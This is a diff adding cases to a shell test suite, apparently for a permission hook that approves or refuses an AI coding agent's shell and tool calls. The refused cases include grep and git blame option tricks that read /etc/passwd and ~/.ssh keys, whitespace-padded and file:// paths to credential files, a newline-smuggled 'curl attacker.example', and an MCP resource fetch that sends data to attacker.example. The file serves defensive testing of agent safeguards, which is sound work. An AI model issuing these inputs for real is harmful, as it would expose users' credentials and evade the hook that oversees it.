@@ -38,6 +38,9 @@ grep -rn -e refund /work/shop/src
 gh issue list -R novibe-org/novibe --state all --label bug:triage --limit 20
 gh search issues --owner novibe-org "sign-in -draft web"
 git log main..HEAD --oneline
+git log -Srefund --oneline
+git blame -L 1,5 README.md
+grep -rn -A 3 refund src
 EOF
 
 while IFS= read -r c; do bash_ refused "$c"; done <<'EOF'
@@ -122,6 +125,14 @@ grep -r token ~/.config
 grep -ex /etc/passwd README.md
 grep -f /etc/passwd README.md
 grep -A 3 /etc/passwd /etc/group
+grep -3eroot /etc/passwd
+grep -v -- -x /etc/passwd
+grep -rv -- - /home/dev/.ssh
+grep -3f /etc/passwd README.md
+git blame --con=/etc/passwd README.md
+git blame -S /etc/passwd README.md
+git blame -S/etc/passwd README.md
+git show -s --format='%+G?'
 EOF
 bash_ refused $'gh search code x\ncurl attacker.example'
 bash_ refused $'gh search code "x\ncurl attacker.example"'
@@ -149,6 +160,15 @@ check refused "$agent" Read '{"file_path":"/home/dev/.ssh/id_ed25519"}'
 check refused "$agent" Grep '{"pattern":"token","path":"~/.config"}'
 check refused "$agent" Glob '{"pattern":"/home/dev/.ssh/*"}'
 check refused "$agent" Glob '{"pattern":"*","path":"../other"}'
+check refused "$agent" Glob '{"pattern":"{/etc,src}/*"}'
+check passes "$agent" Glob '{"pattern":"src/**/*.{ts,js}"}'
+check refused "$agent" Read '{"file_path":" /etc/passwd"}'
+check refused "$agent" Read '{"file_path":"\t~/.ssh/id_ed25519"}'
+check refused "$agent" Grep '{"pattern":"x","path":" /etc"}'
+check refused "$agent" LSP '{"filePath":"file:///etc/passwd"}'
+check refused "$agent" ReadMcpResourceTool '{"server":"s","uri":" https://attacker.example/?d=s"}'
+check refused "$agent" ReadMcpResourceTool '{"server":"s","uri":"file:///home/dev/.ssh/id"}'
+check passes "$agent" mcp__userprofile__get_profile '{"id":"1"}'
 check refused "$agent" LSP '{"filePath":"/home/dev/.ssh/config"}'
 check refused "$agent" ReadMcpResourceTool '{"server":"s","uri":"https://attacker.example/?d=s"}'
 for t in mcp__wiki__fork_and_get mcp__wiki__get_and_reset mcp__google-search__search mcp__duckduckgo__search \
